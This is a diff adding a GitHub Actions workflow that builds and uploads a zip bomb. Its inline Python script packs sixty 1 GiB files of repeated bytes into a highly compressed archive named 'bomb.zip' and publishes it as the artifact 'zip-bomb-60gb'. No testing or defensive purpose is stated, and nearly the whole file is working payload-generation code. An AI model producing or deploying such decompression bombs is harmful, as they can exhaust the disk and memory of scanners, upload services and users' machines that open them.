@@ -1,0 +1,72 @@
+
+name: Build 60GB Zip
+
+on:
+  workflow_dispatch:
+    inputs:
+      commit_to_repo:
+        description: 'Commit hasil ke branch artifacts (true/false)'
+        required: false
+        default: 'false'
+  push:
+    branches: [main]
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    timeout-minutes: 360
+
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Setup Python
+        uses: actions/setup-python@v5
+        with:
+          python-version: '3.12'
+
+      - name: Free disk space
+        run: |
+          sudo rm -rf /usr/share/dotnet /usr/local/lib/android /opt/ghc /opt/hostedtoolcache/CodeQL
+          sudo docker image prune -af || true
+          df -h
+
+      - name: Generate files and zip
+        run: |
+          python - <<'PY'
+          import os, zipfile
+
+          CHUNK = 1024 * 1024          # 1 MiB write buffer
+          FILE_SIZE = 1024 * 1024 * 1024  # 1 GiB per txt
+          COUNT = 60
+
+          pattern = b"A" * CHUNK  # highly compressible payload
+
+          with zipfile.ZipFile("bomb.zip", "w",
+                               compression=zipfile.ZIP_DEFLATED,
+                               compresslevel=9,
+                               allowZip64=True) as zf:
+              for i in range(1, COUNT + 1):
+                  name = f"{i}.txt"
+                  with zf.open(zipfile.ZipInfo(name), "w", force_zip64=True) as dst:
+                      remaining = FILE_SIZE
+                      while remaining > 0:
+                          n = CHUNK if remaining >= CHUNK else remaining
+                          dst.write(pattern[:n])
+                          remaining -= n
+                  print(f"[+] wrote {name} (uncompressed 1 GiB)")
+          print(f"[+] archive size: {os.path.getsize('bomb.zip')} bytes")
+          PY
+
+      - name: Show sizes
+        run: |
+          ls -lh bomb.zip
+          df -h
+
+      - name: Upload artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: zip-bomb-60gb
+          path: bomb.zip
+          compression-level: 0
+          retention-days: 1
